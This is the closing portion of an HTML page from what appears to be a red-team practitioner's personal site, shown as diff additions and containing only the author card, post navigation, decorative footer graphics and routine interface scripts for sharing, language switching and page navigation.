+<span>Copy Link</span>
+</button>
+</div>
+</div>
+<div class="post-footer">
+<div class="author-card">
+<img alt="Sabastiaz" class="author-avatar" src="../pic/Sabastiaz_Sly.png"/>
+<div>
+<div class="author-name">Sabastiaz</div>
+<div class="author-creds">Red Team Sorcerer | OSEP | OSCP | CAPE | CPTS | CRTO | C-ADPenX | Tenable.VM Specialist | Tenable Guardian Thailand</div>
+</div>
+</div>
+<div class="post-navlinks">
+<a class="post-navlink prev" href="mouse-of-theseus-wtctt-2026.html"><span class="post-navlink-label">← Previous</span><span class="post-navlink-title">Mouse of Theseus</span></a>
+<a class="post-navlink next" href="wowza-lockdown-wtctt-2026.html"><span class="post-navlink-label">Next →</span><span class="post-navlink-title">Wowza Lockdown</span></a>
+</div>
+<a class="post-back" href="../trials.html">← Back to Trials</a>
+</div>
+</div>
+</div>
+<footer class="gfoot">
+<link href="https://fonts.googleapis.com/css2?family=Great+Vibes&amp;display=swap" rel="stylesheet"/>
+<div class="gf-scroll">
+<svg aria-hidden="true" class="gf-rope" viewbox="0 0 200 120"><path d="M70 60 C 40 20, 10 30, 0 10"></path><path d="M70 64 C 45 70, 20 100, 0 112"></path><path d="M78 56 C 100 10, 130 4, 150 0"></path></svg>
+<svg aria-hidden="true" class="gf-wax" viewbox="0 0 120 132">
+<defs><radialgradient cx="38%" cy="32%" id="gfw" r="75%"><stop offset="0" stop-color="#c2283a"></stop><stop offset=".55" stop-color="#7d0f1e"></stop><stop offset="1" stop-color="#4a0510"></stop></radialgradient>
+<lineargradient id="gfg" x1="0" x2="0" y1="0" y2="1"><stop offset="0" stop-color="#f6dc93"></stop><stop offset="1" stop-color="#b88a35"></stop></lineargradient></defs>
+<path d="M60 4c9 0 13 6 21 7s14 3 18 11 9 12 10 20-1 14 2 22-3 15-8 21-9 11-17 13c-4 1-5 6-5 12s-3 9-5 9-4-4-4-9 0-9-4-9c-6 0-10 4-12 9-1 4-3 7-5 6s-2-6-1-10 0-8-5-10c-7-3-12-8-15-15S9 69 10 61 6 47 11 39s6-14 13-19S36 12 43 9 51 4 60 4z" fill="url(#gfw)"></path>
+<circle cx="60" cy="58" fill="none" opacity=".55" r="37" stroke="#3d040c" stroke-width="3"></circle>
+<circle cx="60" cy="58" fill="#8f1424" r="33" stroke="#c1424f" stroke-opacity=".35"></circle>
+<g fill="url(#gfg)"><ellipse cx="53.5" cy="82.1" rx="4.4" ry="1.9" transform="rotate(195 53.5 82.1)"></ellipse><ellipse cx="45.7" cy="78.5" rx="4.4" ry="1.9" transform="rotate(215 45.7 78.5)"></ellipse><ellipse cx="39.5" cy="72.3" rx="4.4" ry="1.9" transform="rotate(235 39.5 72.3)"></ellipse><ellipse cx="35.9" cy="64.5" rx="4.4" ry="1.9" transform="rotate(255 35.9 64.5)"></ellipse><ellipse cx="35.1" cy="55.8" rx="4.4" ry="1.9" transform="rotate(275 35.1 55.8)"></ellipse><ellipse cx="37.3" cy="47.4" rx="4.4" ry="1.9" transform="rotate(295 37.3 47.4)"></ellipse><ellipse cx="42.3" cy="40.3" rx="4.4" ry="1.9" transform="rotate(315 42.3 40.3)"></ellipse> <ellipse cx="66.5" cy="82.1" rx="4.4" ry="1.9" transform="rotate(-15 66.5 82.1)"></ellipse><ellipse cx="74.3" cy="78.5" rx="4.4" ry="1.9" transform="rotate(-35 74.3 78.5)"></ellipse><ellipse cx="80.5" cy="72.3" rx="4.4" ry="1.9" transform="rotate(-55 80.5 72.3)"></ellipse><ellipse cx="84.1" cy="64.5" rx="4.4" ry="1.9" transform="rotate(-75 84.1 64.5)"></ellipse><ellipse cx="84.9" cy="55.8" rx="4.4" ry="1.9" transform="rotate(-95 84.9 55.8)"></ellipse><ellipse cx="82.7" cy="47.4" rx="4.4" ry="1.9" transform="rotate(-115 82.7 47.4)"></ellipse><ellipse cx="77.7" cy="40.3" rx="4.4" ry="1.9" transform="rotate(-135 77.7 40.3)"></ellipse></g>
+<path d="M60 27l2 5 5 0-4 3 2 5-5-3-5 3 2-5-4-3 5 0z" fill="url(#gfg)"></path>
+<text fill="url(#gfg)" font-family="Cinzel, serif" font-size="32" font-weight="700" text-anchor="middle" x="60" y="74">S</text>
+</svg>
+<svg aria-hidden="true" class="gf-crest2" viewbox="0 0 120 120">
+<g fill="none" stroke="currentColor" stroke-width="1.6"><path d="M38 22h44v34c0 20-12 32-22 38-10-6-22-18-22-38z"></path><path d="M43 27h34v29c0 16-9 26-17 31-8-5-17-15-17-31z" stroke-width=".9"></path>
+<path d="M30 34c-12 18-8 44 14 60M90 34c12 18 8 44-14 60"></path><path d="M40 98h40l-4 8H44z"></path></g>
+<g fill="currentColor"><ellipse cx="46.3" cy="97.6" rx="4.4" ry="1.9" transform="rotate(200 46.3 97.6)"></ellipse><ellipse cx="34.3" cy="90.6" rx="4.4" ry="1.9" transform="rotate(220 34.3 90.6)"></ellipse><ellipse cx="25.4" cy="80.0" rx="4.4" ry="1.9" transform="rotate(240 25.4 80.0)"></ellipse><ellipse cx="20.6" cy="66.9" rx="4.4" ry="1.9" transform="rotate(260 20.6 66.9)"></ellipse><ellipse cx="20.6" cy="53.1" rx="4.4" ry="1.9" transform="rotate(280 20.6 53.1)"></ellipse><ellipse cx="73.7" cy="97.6" rx="4.4" ry="1.9" transform="rotate(-20 73.7 97.6)"></ellipse><ellipse cx="85.7" cy="90.6" rx="4.4" ry="1.9" transform="rotate(-40 85.7 90.6)"></ellipse><ellipse cx="94.6" cy="80.0" rx="4.4" ry="1.9" transform="rotate(-60 94.6 80.0)"></ellipse><ellipse cx="99.4" cy="66.9" rx="4.4" ry="1.9" transform="rotate(-80 99.4 66.9)"></ellipse><ellipse cx="99.4" cy="53.1" rx="4.4" ry="1.9" transform="rotate(-100 99.4 53.1)"></ellipse></g>
+<text fill="currentColor" font-family="Cinzel, serif" font-size="26" font-weight="700" text-anchor="middle" x="60" y="68">S</text>
+</svg>
+<div class="gf-scroll-k">✦ Sealed by the hand of ✦</div><div class="gf-sig">Sabastiaz<svg aria-hidden="true" class="gf-swoosh" preserveaspectratio="none" viewbox="0 0 400 30"><path d="M2 22 C 80 30, 160 4, 250 14 S 360 18, 398 6"></path></svg></div>
+<div class="gf-real">Ratthapong Sommanus</div>
+<div class="gf-roles">Red Team Sorcerer · Cybersecurity Assessment Specialist · Founder of Wowza Group</div></div>
+<div class="gf-main">
+<div class="gf-brand"><div aria-hidden="true" class="gf-crest"><span>S</span></div>
+<div><div class="gf-name">Sabastiaz</div><div class="gf-rn">Ratthapong Sommanus</div>
+<p class="gf-quote">“Where curiosity becomes knowledge, and knowledge becomes power.”</p>
+<ul class="gf-roles2"><li>🛡️ Red Team Sorcerer</li><li>📜 Cybersecurity Assessment Specialist</li><li>👥 Founder of Wowza Group</li></ul></div></div>
+<div class="gf-links"><div class="gf-col"><h4><span>🪄</span>The Wizard</h4><ul><li><a href="../index.html">Home</a></li><li><a href="../about.html">About</a></li><li><a href="../skills.html">Spells (Certifications)</a></li><li><a href="../honor.html">Honours (Awards)</a></li></ul></div><div class="gf-col"><h4><span>📚</span>The Archives</h4><ul><li><a href="../tools.html">Arsenal (Tools)</a></li><li><a href="../trials.html">Trials (Labs &amp; Challenges)</a></li><li><a href="../writings.html">Tomes (Blog &amp; Research)</a></li><li><a href="../changelog.html">Updates (Changelog)</a></li></ul></div><div class="gf-col"><h4><span>🏰</span>The World</h4><ul><li><a href="../wowza.html">WOWZA (Community)</a></li><li><a href="../event.html">Events</a></li><li><a href="../book-of-light.html">The Book of Light</a></li><li><a href="../cocacola.html">Coca-Cola Shrine 🥤</a></li></ul></div><div class="gf-col"><h4><span>✉️</span>Owl Post</h4><ul><li><a href="../contact.html">Contact</a></li><li><a href="https://www.linkedin.com/in/ratthapong-sommanus-465b661b2/" rel="noopener" target="_blank">LinkedIn ↗</a></li><li><a href="https://github.com/Sabastiaz" rel="noopener" target="_blank">GitHub ↗</a></li><li><a href="https://medium.com/@sabastiaz" rel="noopener" target="_blank">Medium ↗</a></li><li><a href="https://facebook.com/sabastian.fhantomhive" rel="noopener" target="_blank">Facebook ↗</a></li></ul></div></div>
+<div class="gf-socrow"><a aria-label="Email" class="gf-soc" href="mailto:ratthapong_c@hotmail.com">✉️</a><a aria-label="LinkedIn" class="gf-soc" href="https://www.linkedin.com/in/ratthapong-sommanus-465b661b2/" rel="noopener" target="_blank">in</a><a aria-label="GitHub" class="gf-soc" href="https://github.com/Sabastiaz" rel="noopener" target="_blank">🐙</a><a aria-label="Medium" class="gf-soc" href="https://medium.com/@sabastiaz" rel="noopener" target="_blank">M</a><a aria-label="Facebook" class="gf-soc" href="https://facebook.com/sabastian.fhantomhive" rel="noopener" target="_blank">f</a></div>
+<div class="gf-base">© 2026 Sabastiaz. All rights reserved.<b>✦ Mischief Managed ✦</b></div>
+</div></footer>
+<script src="../stars.js"></script>
+<script src="../notif.js"></script>
+<script>
+  const ham = document.getElementById('nav-hamburger');
+  const ul  = document.querySelector('.nav-links');
+  if (ham) ham.addEventListener('click', () => {
+    const open = ham.getAttribute('aria-expanded') === 'true';
+    ham.setAttribute('aria-expanded', String(!open));
+    ul.classList.toggle('open', !open);
+  });
+</script>
+<script>
+(function(){
+  var u=encodeURIComponent(location.href);
+  var t=encodeURIComponent(document.title);
+  var x=document.querySelector('.share-x');
+  var li=document.querySelector('.share-li');
+  var fb=document.querySelector('.share-fb');
+  if(x)x.href='https://twitter.com/intent/tweet?url='+u+'&text='+t;
+  if(li)li.href='https://www.linkedin.com/sharing/share-offsite/?url='+u;
+  if(fb)fb.href='https://www.facebook.com/sharer/sharer.php?u='+u;
+})();
+function copyLink(btn){
+  navigator.clipboard.writeText(location.href).then(function(){
+    var span=btn.querySelector('span');
+    span.textContent='✓ Copied!';
+    btn.style.color='var(--gold)';
+    btn.style.borderColor='var(--gold)';
+    setTimeout(function(){span.textContent='Copy Link';btn.style.color='';btn.style.borderColor='';},2000);
+  });
+}
+</script>
+<script>
+(function(){
+  var pill=document.getElementById('lang-pill');
+  if(!pill)return;
+  var m=document.documentElement.className.match(/lang-(\w+)/);
+  var lang=m?m[1]:'th';
+  function set(l){
+    document.documentElement.classList.remove('lang-th','lang-en');
+    document.documentElement.classList.add('lang-'+l);
+    localStorage.setItem('siteLang',l);
+    pill.querySelector('.lang-th').classList.toggle('active',l==='th');
+    pill.querySelector('.lang-en').classList.toggle('active',l==='en');
+  }
+  pill.querySelector('.lang-th').addEventListener('click',function(e){e.preventDefault();set('th');});
+  pill.querySelector('.lang-en').addEventListener('click',function(e){e.preventDefault();set('en');});
+  set(lang);
+})();
+</script>
+
+<script>
+(function(){
+  var toggle=document.getElementById('toc-toggle');
+  var panel=document.getElementById('toc-panel');
+  var list=document.getElementById('toc-list');
+  if(!toggle||!panel||!list)return;
+  toggle.addEventListener('click',function(){panel.classList.toggle('open');});
+
+  function build(){
+    var lang=document.documentElement.className.match(/lang-(\w+)/);
+    lang=lang?lang[1]:'th';
+    var body=document.querySelector('.post-body.lb[lang="'+lang+'"]');
+    list.innerHTML='';
+    if(!body)return;
+    var heads=body.querySelectorAll('h2');
+    heads.forEach(function(h){
+      var id=h.id;
+      var li=document.createElement('li');
+      var a=document.createElement('a');
+      a.href='#'+id;
+      a.textContent=h.textContent;
+      a.addEventListener('click',function(e){
+        e.preventDefault();
+        document.getElementById(id).scrollIntoView({behavior:'smooth',block:'start'});
+        panel.classList.remove('open');
+      });
+      li.appendChild(a);
+      list.appendChild(li);
+    });
+  }
+  build();
+  new MutationObserver(build).observe(document.documentElement,{attributes:true,attributeFilter:['class']});
+})();
+</script>
+
+<button id="back-to-top" aria-label="Back to top">↑</button>
+<script>
+(function(){
+  var btn=document.getElementById('back-to-top');
+  window.addEventListener('scroll',function(){btn.classList.toggle('visible',window.scrollY>300);},{passive:true});
+  btn.addEventListener('click',function(){window.scrollTo({top:0,behavior:'smooth'});});
+})();
+</script>
+<script data-goatcounter="https://sabastiaz.goatcounter.com/count" async src="//gc.zgo.at/count.js"></script>
+</body>
+</html>
